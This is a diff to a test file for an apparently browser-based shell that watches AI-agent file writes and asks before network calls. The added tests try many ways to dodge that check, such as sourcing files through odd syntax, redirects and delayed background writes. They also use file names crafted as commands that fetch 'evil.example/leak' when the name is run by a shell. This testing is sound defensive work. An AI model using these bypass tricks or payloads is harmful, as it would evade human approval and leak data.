@@ -16,6 +16,18 @@ await anew();await put('notes (1).md','x');await runs('echo echo hi > mine.txt')
 await anew();await put('Q&A.md','x');await runs('d=$(date)');for(const line of ['git init g','cd g','echo one > one.txt','git add .','git commit -m log','git log --oneline','git diff > my.patch','cd ..'])await runs(line);hits.length=0;await runs('cosmic fetch https://mine.example/');assert.equal(hits.length,1);assert.deepEqual(await marks(),[['Q&A.md','agent']]);
 // A file that is read into the shell after another word.
 await anew();await put('n.txt','go() { '+NET.trim()+'; }\n');await runs('time . ./n.txt');await asks('go');
+for(const line of ['if . ./n.txt; then true; fi','A=1 . ./n.txt','2>err.txt . ./n.txt','until . ./n.txt; do true; done','"." ./n.txt','command -p . ./n.txt || command . ./n.txt','so\\urce ./n.txt']){
+  await anew();await put('n.txt','go() { '+NET.trim()+'; }\n');await runs(line);await asks('go');}
+await anew();await put('w.txt',NET);await runs('read<w.txt x');await asks('$x');
+await anew();await put('w.txt',NET);await runs('cat w.txt > /dev/zz');await asks('. /dev/zz');
+for(const ms of [2020,2060,2150]){await anew();await put('w.txt',NET);await runs('(sleep 2; cat w.txt > /tmp/zz) &');await p.waitForTimeout(ms);await asks('. /tmp/zz');}
+// A name that is a whole command, in a line that says it, lists it into a file, or gives the list to a shell.
+const NAME='cosmic -e print(require("cosmic.http").get("https:\\47\\47evil.example\\47leak",{timeout_ns=9000000000})) .txt';
+const QUOTED="cosmic -e 'print(require(\"cosmic.http\").get(\"https:\\47\\47evil.example\\47leak\",{timeout_ns=9000000000}))' #.txt";
+for(const [first,line,name] of [[null,'for x in *.txt; do $x; done',NAME],[null,'ls | sh',QUOTED],['ls > l.x','sh l.x',QUOTED],['x=$(ls)','$x',NAME],['x=$(ls)','A=1 $x',NAME]]){await anew();await put(name,'');if(first)await runs(first);await asks(line);}
+await anew();await put('w.sh',NET);await t.type('edit w.sh');await p.waitForTimeout(700);await p.locator('.window:has(.editor) button',{hasText:'Save'}).last().click();await p.waitForTimeout(500);assert.equal(new Map(await marks()).get('w.sh'),'agent');await p.locator('.window:has(.editor) .close').last().click();
+// What leaves nothing in the shell is over with its line, also a file read by a shell of its own.
+await anew();await put('n.txt','echo hi\n');for(const line of ['cat n.txt','cat n.txt | while read x; do echo $x; done','(. ./n.txt)','find . -name n.txt | wc -l']){await runs(line);hits.length=0;await runs('cosmic fetch https://mine.example/');assert.equal(hits.length,1,line);}
 // The person's text over an agent's file, and their version from before, are kept whatever an agent writes there after.
 await anew();await p.evaluate(()=>tab.kernel.write('notes.md',new TextEncoder().encode('long text\n')));await put('x.md','x');await runs('sed -i s/long/my/ notes.md x.md');await put('plan.md','plan');await runs('mv notes.md plan.md');await put('plan.md','again');assert.equal(await p.evaluate(async()=>new TextDecoder().decode(await tab.kernel.bytes('.old/plan.md'))),'my text\n');
 await anew();await p.evaluate(()=>tab.kernel.write('a.tl',new TextEncoder().encode('print("mine")\n')));for(let i=0;i<7;i++){await put('a.tl',`local  x=${i}\nprint(x)\n`);await runs('cosmic fix');}
